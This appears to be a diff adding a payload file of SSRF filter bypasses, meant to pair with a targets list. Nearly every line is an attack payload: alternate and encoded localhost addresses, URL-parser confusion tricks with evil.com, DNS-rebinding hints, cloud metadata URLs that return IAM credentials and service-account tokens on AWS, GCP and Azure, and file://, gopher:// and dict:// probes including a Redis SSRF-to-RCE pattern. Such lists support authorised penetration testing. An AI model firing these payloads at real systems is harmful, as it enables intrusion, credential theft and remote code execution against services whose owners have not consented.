@@ -1,0 +1,36 @@
+# SSRF filter bypasses — when http://127.0.0.1 / localhost is blocked. Pair with ssrf/targets.txt.
+# --- Alternate localhost representations ---
+http://127.0.0.1
+http://127.1
+http://127.0.1
+http://0.0.0.0
+http://0
+http://[::1]
+http://[::]
+http://localhost
+http://localtest.me
+http://127.0.0.1.nip.io
+# --- IP encoding tricks (all = 127.0.0.1) ---
+http://2130706433        # decimal
+http://0x7f000001        # hex
+http://0177.0.0.1        # octal
+http://0x7f.0x0.0x0.0x1
+http://127.0.0.1:80
+# --- Confuse the URL parser (credentials/fragment/at) ---
+http://evil.com@127.0.0.1
+http://127.0.0.1#@evil.com
+http://127.0.0.1%2f%2e%2e
+http://expected-host.evil.com
+http://①②⑦.⓪.⓪.①            # unicode digit lookalikes
+# --- DNS rebinding / redirect to internal ---
+# host that resolves to a public IP first, then 127.0.0.1 (rebind.network, 1u.ms)
+# or point to an open redirect that 302s to http://169.254.169.254/
+# --- Cloud metadata (the goal on many SSRFs) ---
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/api/token            # IMDSv2 (PUT + header)
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+http://169.254.169.254/metadata/instance?api-version=2021-02-01   # Azure
+# --- Non-HTTP schemes to probe ---
+file:///etc/passwd
+gopher://127.0.0.1:6379/_   # Redis / SSRF-to-RCE
+dict://127.0.0.1:11211/
